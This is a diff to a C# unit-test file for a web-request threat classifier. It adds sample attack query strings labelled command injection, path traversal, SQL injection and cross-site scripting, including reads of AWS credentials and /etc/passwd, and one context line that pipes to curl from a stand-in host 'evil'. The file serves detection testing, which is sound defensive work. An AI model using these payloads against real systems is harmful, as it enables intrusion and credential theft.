@@ -40,7 +40,20 @@ public class ThreatSignalsClassifierTests
     [InlineData("?x=`whoami`", "Command injection")]
     [InlineData("a=1&cmd=whoami", "Command injection")]                            // a web shell
     [InlineData("?cmd=cat+/etc/hosts", "Command injection")]
-    [InlineData("?x=1&id", "Command injection")]
+    [InlineData("?ip=192.0.2.1;id", "Command injection")]
+    [InlineData("?ip=192.0.2.1%26%26id", "Command injection")]                       // an encoded & is the value's
+    [InlineData("?user=;id;", "Command injection")]
+    [InlineData("1+1&&cat+~/.aws/credentials+1", "Command injection")]             // these four from a real log
+    [InlineData("log=;echo%20abc%20|%20id", "Command injection")]
+    [InlineData("a=1&proto=;ls>/tmp/a.html;", "Command injection")]
+    [InlineData("mdc=echo%20YWJj%7Cbase64%20-d", "Command injection")]
+    [InlineData("a=1&&id=7&&cat=3", null)]
+    [InlineData("?f=x|cat${IFS}/etc/hosts", "Command injection")]
+    [InlineData("?f=/./etc/./passwd", "Path traversal")]
+    [InlineData("?id=1 union all select null,null", "SQL injection")]
+    [InlineData("?id=1' union select user()", "SQL injection")]
+    [InlineData("?id=1'; select pwd from users", "SQL injection")]
+    [InlineData("?u=javascript://%250aalert(1)", "Cross-site scripting")]
     [InlineData("page=2&id=7", null)]                                              // a parameter's name isn't a command
     [InlineData("?m=12&cat=3&cmd=list", null)]
     [InlineData("?cmd=|curl http://evil/sh", "Command injection")]
